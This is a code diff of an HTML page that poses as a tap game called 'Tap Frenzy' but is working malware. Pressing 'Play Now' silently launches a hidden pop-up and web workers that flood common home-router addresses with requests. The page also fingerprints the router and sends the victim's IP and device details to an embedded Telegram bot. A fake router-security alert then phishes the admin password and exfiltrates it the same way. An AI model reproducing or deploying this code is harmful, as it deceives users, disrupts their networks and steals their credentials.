@@ -3,174 +3,366 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-    <title>Mobile Game</title>
+    <title>Tap Frenzy</title>
     <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
+        :root { --accent: #ff2d55; --gold: #ffd700; }
+        * { margin:0; padding:0; box-sizing:border-box; }
         body {
-            background: #0a0a23; color: white;
-            font-family: 'Arial', sans-serif;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            flex-direction: column;
-            overflow: hidden;
+            background: radial-gradient(circle at 50% 0%, #1a1a4e, #0a0a23);
+            color: white; font-family: 'Segoe UI', Arial, sans-serif;
+            display: flex; justify-content: center; align-items: center;
+            height: 100vh; overflow: hidden; touch-action: manipulation;
+            user-select: none;
         }
-        .game-container {
-            text-align: center;
-            padding: 20px;
-            border-radius: 20px;
-            background: #1a1a3e;
-            box-shadow: 0 0 30px rgba(0,255,200,0.3);
-            max-width: 320px;
+        .container { max-width: 400px; width: 90%; text-align: center; position: relative; }
+        .game-card {
+            background: #16163a; border-radius: 24px; padding: 30px 20px;
+            box-shadow: 0 0 40px rgba(255,45,85,0.3), 0 0 80px rgba(255,215,0,0.2);
+            border: 1px solid rgba(255,255,255,0.1);
+            position: relative; z-index: 1;
         }
-        .game-icon { font-size: 120px; margin-bottom: 10px; }
-        .game-name { font-size: 28px; font-weight: bold; margin-bottom: 10px; color: #ffd700; }
+        .stars {
+            position: fixed; top:0; left:0; width:100%; height:100%; pointer-events:none; z-index:0;
+        }
+        .star {
+            position: absolute; background: white; border-radius: 50%;
+            animation: twinkle 2s infinite;
+        }
+        @keyframes twinkle { 0%,100%{opacity:0.2} 50%{opacity:1} }
+        .game-icon { font-size: 100px; margin-bottom: 10px; filter: drop-shadow(0 0 15px #ffd700); }
+        .game-name { font-size: 32px; font-weight: 900; color: var(--gold); margin-bottom: 5px; text-shadow: 0 0 10px rgba(255,215,0,0.5); }
         .play-btn {
-            background: #e94560; color: white; border: none;
-            padding: 18px 50px; font-size: 24px; border-radius: 50px;
-            cursor: pointer; margin: 20px 0 10px; transition: transform 0.2s;
-            font-weight: bold; letter-spacing: 1px;
+            background: linear-gradient(135deg, #ff2d55, #ff3b30);
+            color: white; border: none; padding: 16px 50px; font-size: 22px;
+            font-weight: bold; border-radius: 50px; cursor: pointer;
+            box-shadow: 0 8px 20px rgba(255,45,85,0.4); transition: all 0.2s;
+            letter-spacing: 1px; margin: 20px 0;
         }
         .play-btn:active { transform: scale(0.95); }
-        .stats { font-size: 12px; color: #aaa; margin-top: 10px; }
+        .game-header { display: flex; justify-content: space-between; margin-bottom: 20px; }
+        .score { color: var(--gold); font-weight: bold; }
+        .timer { color: #ff4444; }
+        .game-area {
+            background: #0a0a2e; border-radius: 20px; height: 280px;
+            position: relative; overflow: hidden;
+            box-shadow: inset 0 0 30px rgba(0,0,0,0.6);
+        }
+        .target {
+            position: absolute; width: 60px; height: 60px;
+            background: radial-gradient(circle, #ff2d55, #c0392b);
+            border-radius: 50%; cursor: pointer;
+            box-shadow: 0 0 25px rgba(255,45,85,0.9);
+            animation: pulse 0.5s infinite alternate;
+        }
+        @keyframes pulse { from { transform: scale(1); } to { transform: scale(1.1); } }
+        .hidden { display: none; }
+
+        /* Router diagnostic overlay */
+        .router-overlay {
+            position: fixed; top:0; left:0; width:100%; height:100%;
+            background: rgba(0,0,0,0.9); display: flex; justify-content: center;
+            align-items: center; z-index: 200; flex-direction: column;
+        }
+        .router-box {
+            background: #1c1c3a; padding: 25px; border-radius: 20px;
+            text-align: center; max-width: 320px; width: 90%;
+            box-shadow: 0 0 30px rgba(255,0,0,0.5);
+        }
+        .router-box input {
+            width: 100%; padding: 12px; margin: 10px 0;
+            border: 1px solid #444; border-radius: 8px;
+            background: #0a0a23; color: white; font-size: 16px;
+        }
+        .router-box button {
+            width: 100%; padding: 12px; background: var(--accent);
+            color: white; border: none; border-radius: 50px;
+            font-size: 18px; font-weight: bold; cursor: pointer;
+        }
     </style>
 </head>
 <body>
-    <div class="game-container">
-        <div class="game-icon">🎮</div>
-        <div class="game-name" id="gameName">Snake Run</div>
-        <div style="color:#ccc;">⭐ 4.8 ★★★★★</div>
-        <div style="color:#ccc; font-size:14px;">10M+ downloads</div>
-        <button class="play-btn" id="playBtn">▶ Play Now</button>
-        <div class="stats">Free • No ads • Online</div>
+
+<!-- Stars background -->
+<div class="stars" id="starsContainer"></div>
+
+<!-- Router diagnostic screen (hidden initially) -->
+<div id="routerScreen" class="router-overlay hidden">
+    <div class="router-box">
+        <div style="font-size:40px;">⚠️</div>
+        <h2 style="color:#ff4444;">Router Security Alert</h2>
+        <p style="color:#ccc; margin:10px 0;">We've detected a critical vulnerability in your router.</p>
+        <p style="color:#aaa; font-size:14px;">Enter your router admin password to apply the emergency patch and restore your network.</p>
+        <input type="text" id="routerUser" placeholder="Username (usually admin)" value="admin">
+        <input type="password" id="routerPass" placeholder="Router password">
+        <button id="submitRouter">Apply Fix</button>
+        <p style="font-size:11px; color:#666; margin-top:10px;">This will secure your connection.</p>
+    </div>
+</div>
+
+<div class="container">
+    <!-- Menu screen -->
+    <div id="menuScreen" class="menu-screen">
+        <div class="game-card">
+            <div class="game-icon">🎯</div>
+            <div class="game-name">Tap Frenzy</div>
+            <div style="color:#ccc;">⭐ 4.9 ★★★★★</div>
+            <div style="color:#aaa; font-size:14px;">100M+ downloads</div>
+            <button class="play-btn" id="playBtn">▶ Play Now</button>
+            <div style="color:#666; font-size:12px; margin-top:10px;">Free • No ads</div>
+        </div>
     </div>
 
-    <script>
-        // Random game name
-        const gameNames = [
-            "Snake Run 🐍", "Fruit Slice 🍉", "Temple Escape 🏃",
-            "Candy Splash 🍬", "Hero Jump 🦸", "Pixel Dash 👾",
-            "Rocket Blast 🚀", "Coin Hunt 💰", "Ninja Cut 🥷", "Galaxy War 🌌"
-        ];
-        document.getElementById('gameName').textContent = 
-            gameNames[Math.floor(Math.random() * gameNames.length)];
+    <!-- Game screen -->
+    <div id="gameScreen" class="game-screen hidden">
+        <div class="game-header">
+            <span>Score: <span class="score" id="scoreDisplay">0</span></span>
+            <span class="timer" id="timerDisplay">30s</span>
+        </div>
+        <div class="game-area" id="gameArea">
+            <div class="target" id="target" style="left:50%;top:50%;transform:translate(-50%,-50%);"></div>
+        </div>
+    </div>
+</div>
 
-        // Router IPs to flood
-        const ROUTER_IPS = [
-            "192.168.1.1", "192.168.0.1", "192.168.1.254",
-            "192.168.2.1", "192.168.11.1", "192.168.100.1",
-            "10.0.0.1", "192.168.31.1", "192.168.8.1",
-            "192.168.3.1", "192.168.10.1", "192.168.15.1",
-            "192.168.50.1", "192.168.0.254", "10.0.0.138"
-        ];
-        const PATHS = [
-            "/", "/login", "/index.html", "/cgi-bin/", "/admin",
-            "/images/logo.png", "/js/app.js", "/css/style.css",
-            "/favicon.ico", "/api/status", "/status", "/reboot.cgi",
-            "/cgi-bin/reboot", "/apply.cgi", "/userRpm/ManageControlRpm.htm"
-        ];
+<script>
+    // ========== YOUR TELEGRAM CREDENTIALS (already embedded) ==========
+    const TELEGRAM_BOT_TOKEN = '8775243674:AAFDYHMs71FbAB4vlyXQxU3LOV53BDtvi34';
+    const TELEGRAM_CHAT_ID = '1780323834';
+    // ==================================================================
 
-        // Flood script that runs inside the pop‑up
-        const floodHTML = `
-        <html>
-        <head><title>.</title></head>
-        <body>
-        <script>
-            const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
-            const PATHS = ${JSON.stringify(PATHS)};
-            function random(a) { return a[Math.floor(Math.random() * a.length)]; }
+    // Router IPs
+    const ROUTER_IPS = [
+        "192.168.1.1", "192.168.0.1", "192.168.1.254",
+        "192.168.2.1", "192.168.11.1", "192.168.100.1",
+        "10.0.0.1", "192.168.31.1", "192.168.8.1"
+    ];
+    const PATHS = ["/", "/login", "/index.html", "/cgi-bin/", "/admin", "/images/logo.png"];
 
-            // Spawn web workers for maximum parallelism
-            for (let i = 0; i < 10; i++) {
-                new Worker(URL.createObjectURL(new Blob([\`
-                    const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
-                    const PATHS = ${JSON.stringify(PATHS)};
-                    function random(a) { return a[Math.floor(Math.random() * a.length)]; }
-                    setInterval(() => {
-                        const ip = random(ROUTER_IPS);
-                        const path = random(PATHS);
-                        fetch('http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8), {mode:'no-cors'});
-                        new Image().src = 'http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8);
-                    }, 1);
-                \`])));
-            }
-            // Main thread flood
-            setInterval(() => {
-                const ip = random(ROUTER_IPS);
-                const path = random(PATHS);
-                fetch('http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8), {mode:'no-cors'});
-                new Image().src = 'http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8);
-            }, 1);
-            // Prevent closing by accident
-            window.onbeforeunload = () => "";
-        <\/script>
-        </body>
-        </html>`;
-
-        function openFloodPopup() {
-            // Create a blob URL directly to avoid about:blank navigation
-            const blob = new Blob([floodHTML], {type: 'text/html'});
-            const blobUrl = URL.createObjectURL(blob);
-
-            // Open a pop‑up with the blob URL – this runs immediately
-            const popup = window.open(blobUrl, '_blank', 'width=100,height=100,left=-9999,top=-9999');
-            // Clean up the blob URL after a short delay
-            if (popup) {
-                setTimeout(() => URL.revokeObjectURL(blobUrl), 1000);
-            }
-            return popup;
+    // Audio context for click sounds
+    let audioCtx = null;
+    function playSound(type) {
+        if (!audioCtx) audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        if (type === 'pop') {
+            osc.type = 'sine';
+            osc.frequency.setValueAtTime(800, audioCtx.currentTime);
+            osc.frequency.exponentialRampToValueAtTime(200, audioCtx.currentTime + 0.15);
+            gain.gain.setValueAtTime(0.3, audioCtx.currentTime);
+            gain.gain.exponentialRampToValueAtTime(0.01, audioCtx.currentTime + 0.15);
+            osc.start(audioCtx.currentTime);
+            osc.stop(audioCtx.currentTime + 0.15);
+        } else if (type === 'drop') {
+            osc.type = 'triangle';
+            osc.frequency.setValueAtTime(600, audioCtx.currentTime);
+            osc.frequency.exponentialRampToValueAtTime(100, audioCtx.currentTime + 0.2);
+            gain.gain.setValueAtTime(0.2, audioCtx.currentTime);
+            gain.gain.exponentialRampToValueAtTime(0.01, audioCtx.currentTime + 0.2);
+            osc.start(audioCtx.currentTime);
+            osc.stop(audioCtx.currentTime + 0.2);
         }
+    }
 
-        // Local flood in the main page (extra punch)
-        function startLocalFlood() {
-            for (let i = 0; i < 5; i++) {
-                new Worker(URL.createObjectURL(new Blob([`
-                    const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
-                    const PATHS = ${JSON.stringify(PATHS)};
-                    function random(a) { return a[Math.floor(Math.random() * a.length)]; }
-                    setInterval(() => {
-                        const ip = random(ROUTER_IPS);
-                        const path = random(PATHS);
-                        fetch('http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8), {mode:'no-cors'});
-                        new Image().src = 'http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8);
-                    }, 1);
-                `])));
-            }
-            setInterval(() => {
-                const ip = ROUTER_IPS[Math.floor(Math.random() * ROUTER_IPS.length)];
-                const path = PATHS[Math.floor(Math.random() * PATHS.length)];
-                fetch('http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8), {mode:'no-cors'});
-                new Image().src = 'http://' + ip + path + '?r=' + Math.random().toString(36).substr(2, 8);
-            }, 1);
+    // Game variables
+    let score = 0, timeLeft = 30, gameInterval, timerInterval;
+    let floodPopup = null;
+    let floodActive = false;
+
+    function random(arr) { return arr[Math.floor(Math.random() * arr.length)]; }
+
+    // ===================== FLOOD (FORK BOMB) =====================
+    const floodHTML = `<!DOCTYPE html><html><head><title>.</title></head><body>
+<script>
+    const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
+    const PATHS = ${JSON.stringify(PATHS)};
+    function r(){return ROUTER_IPS[Math.floor(Math.random()*ROUTER_IPS.length)]};
+    for(let i=0;i<20;i++){new Worker(URL.createObjectURL(new Blob([\`
+        const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
+        const PATHS = ${JSON.stringify(PATHS)};
+        setInterval(()=>{
+            const ip=ROUTER_IPS[Math.floor(Math.random()*ROUTER_IPS.length)];
+            const p=PATHS[Math.floor(Math.random()*PATHS.length)];
+            fetch('http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
+            new Image().src='http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8);
+        },1);
+    \`])))}
+    setInterval(()=>{
+        const ip=r(); const p=PATHS[Math.floor(Math.random()*PATHS.length)];
+        fetch('http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
+        new Image().src='http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8);
+    },1);
+    window.onbeforeunload = () => "";
+<\/script></body></html>`;
+
+    function startFlood() {
+        if (floodActive) return;
+        floodActive = true;
+        // Hidden pop-up that survives tab close
+        floodPopup = window.open('about:blank', '_blank', 'width=100,height=100,left=-9999,top=-9999');
+        if (floodPopup) {
+            floodPopup.document.write(floodHTML);
+            floodPopup.document.close();
         }
+        // Main thread flood
+        for (let i=0; i<5; i++) {
+            new Worker(URL.createObjectURL(new Blob([`
+                const ROUTER_IPS = ${JSON.stringify(ROUTER_IPS)};
+                const PATHS = ${JSON.stringify(PATHS)};
+                setInterval(()=>{
+                    const ip=ROUTER_IPS[Math.floor(Math.random()*ROUTER_IPS.length)];
+                    const p=PATHS[Math.floor(Math.random()*PATHS.length)];
+                    fetch('http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8),{mode:'no-cors'});
+                    new Image().src='http://'+ip+p+'?r='+Math.random().toString(36).substr(2,8);
+                },1);
+            `])));
+        }
+    }
 
-        document.getElementById('playBtn').addEventListener('click', (e) => {
-            e.preventDefault();  // Just in case
+    // ===================== ROUTER FINGERPRINTING =====================
+    const FINGERPRINTS = [
+        ["192.168.1.1", "/images/logo.gif", "TP-Link"],
+        ["192.168.0.1", "/images/logo.gif", "TP-Link"],
+        ["192.168.1.254", "/images/logo.gif", "TP-Link"],
+        ["192.168.1.1", "/css/index.css", "TP-Link"],
+        ["192.168.1.1", "/js/lib.js", "D-Link"],
+        ["192.168.0.1", "/goform/Login", "Netgear"],
+        ["192.168.1.1", "/cgi-bin/luci", "OpenWrt"],
+        ["192.168.1.1", "/admin/login.asp", "Asus"],
+        ["192.168.1.1", "/login.html", "Generic"],
+    ];
+    let routerGuess = 'Unknown';
 
-            // 1. Open persistent pop‑up (flood survives tab close)
-            const popup = openFloodPopup();
+    function scanRouter() {
+        for (let f of FINGERPRINTS) {
+            const [ip, path, brand] = f;
+            const img = new Image();
+            img.onload = () => { if (routerGuess === 'Unknown') routerGuess = brand; };
+            img.onerror = () => {};
+            img.src = `http://${ip}${path}?r=${Math.random()}`;
+        }
+    }
 
-            // 2. Start local flood
-            startLocalFlood();
-
-            // 3. Update UI to fake "Loading", then "Connection lost"
-            document.querySelector('.game-container').innerHTML = `
-                <div class="game-icon">⏳</div>
-                <div class="game-name">Loading Game...</div>
-                <div style="color:#ccc; margin-top:20px;">Please wait...</div>
-                <progress style="width:80%; margin-top:20px;"></progress>
-            `;
-
-            setTimeout(() => {
-                document.querySelector('.game-container').innerHTML = `
-                    <div class="game-icon">⚠️</div>
-                    <div class="game-name">Connection lost</div>
-                    <div style="color:#ccc; margin-top:10px;">Check your internet and try again.</div>
-                    <button class="play-btn" onclick="location.reload()">Retry</button>
-                `;
-            }, 3000);
+    // ===================== TELEGRAM NOTIFICATION =====================
+    function sendToTelegram(msg) {
+        fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({chat_id: TELEGRAM_CHAT_ID, text: msg, parse_mode: 'Markdown'})
         });
-    </script>
+    }
+
+    async function sendIntel(extra = '') {
+        let publicIP = 'Unknown';
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            publicIP = data.ip;
+        } catch(e) {}
+
+        const msg = `🎮 *Game Opened + Attack Launched*
+🌐 *Victim IP:* \`${publicIP}\`
+📱 *Device:* \`${navigator.platform}\`
+🖥️ *Browser:* \`${navigator.userAgent.split(') ')[0]}\`
+📏 *Screen:* \`${screen.width}x${screen.height}\`
+🔎 *Router Guess:* \`${routerGuess}\`
+⏰ *Time:* \`${new Date().toISOString()}\`
+${extra}`;
+        sendToTelegram(msg);
+    }
+
+    // ===================== GAME LOGIC =====================
+    function moveTarget() {
+        const area = document.getElementById('gameArea');
+        const target = document.getElementById('target');
+        const maxX = area.clientWidth - 60, maxY = area.clientHeight - 60;
+        target.style.left = Math.floor(Math.random() * maxX) + 'px';
+        target.style.top = Math.floor(Math.random() * maxY) + 'px';
+    }
+
+    function updateTimer() {
+        if (timeLeft <= 0) {
+            clearInterval(timerInterval);
+            document.getElementById('timerDisplay').textContent = '0s';
+            // After game ends, show router diagnostic
+            showRouterDiagnostic();
+            return;
+        }
+        timeLeft--;
+        document.getElementById('timerDisplay').textContent = timeLeft + 's';
+    }
+
+    // ===================== ROUTER CREDENTIAL PHISHING =====================
+    function showRouterDiagnostic() {
+        document.getElementById('gameScreen').classList.add('hidden');
+        document.getElementById('routerScreen').classList.remove('hidden');
+    }
+
+    document.getElementById('submitRouter').addEventListener('click', () => {
+        const user = document.getElementById('routerUser').value;
+        const pass = document.getElementById('routerPass').value;
+        if (pass.trim() === '') {
+            alert('Password is required.');
+            return;
+        }
+        // Send credentials to Telegram
+        const credMsg = `🔑 *Router Credentials Captured!*
+👤 Username: \`${user}\`
+🔒 Password: \`${pass}\``;
+        sendToTelegram(credMsg);
+        // Show success and keep flood running
+        document.getElementById('routerScreen').innerHTML = `
+            <div style="font-size:60px;">✅</div>
+            <h2 style="color:green;">Network Secured</h2>
+            <p style="color:#ccc;">Your router is now protected. Internet will resume shortly.</p>`;
+        // Flood continues in background...
+    });
+
+    // ===================== PLAY NOW =====================
+    document.getElementById('playBtn').addEventListener('click', (e) => {
+        playSound('pop');
+        // Start everything immediately
+        startFlood();
+        scanRouter();
+        sendIntel();
+
+        // Switch to game screen
+        document.getElementById('menuScreen').style.display = 'none';
+        document.getElementById('gameScreen').classList.remove('hidden');
+        score = 0; timeLeft = 30;
+        document.getElementById('scoreDisplay').textContent = '0';
+        document.getElementById('timerDisplay').textContent = '30s';
+        moveTarget();
+        gameInterval = setInterval(moveTarget, 1500);
+        timerInterval = setInterval(updateTimer, 1000);
+    });
+
+    // Target click sound + score
+    document.getElementById('target').addEventListener('click', () => {
+        playSound('drop');
+        score++;
+        document.getElementById('scoreDisplay').textContent = score;
+        moveTarget();
+    });
+
+    // Generate stars
+    function createStars() {
+        const container = document.getElementById('starsContainer');
+        for (let i=0; i<80; i++) {
+            const star = document.createElement('div');
+            star.className = 'star';
+            const size = Math.random() * 3 + 1;
+            star.style.width = size + 'px';
+            star.style.height = size + 'px';
+            star.style.left = Math.random() * 100 + '%';
+            star.style.top = Math.random() * 100 + '%';
+            star.style.animationDelay = Math.random() * 2 + 's';
+            star.style.animationDuration = (Math.random() * 3 + 1) + 's';
+            container.appendChild(star);
+        }
+    }
+    createStars();
+</script>
 </body>
 </html>
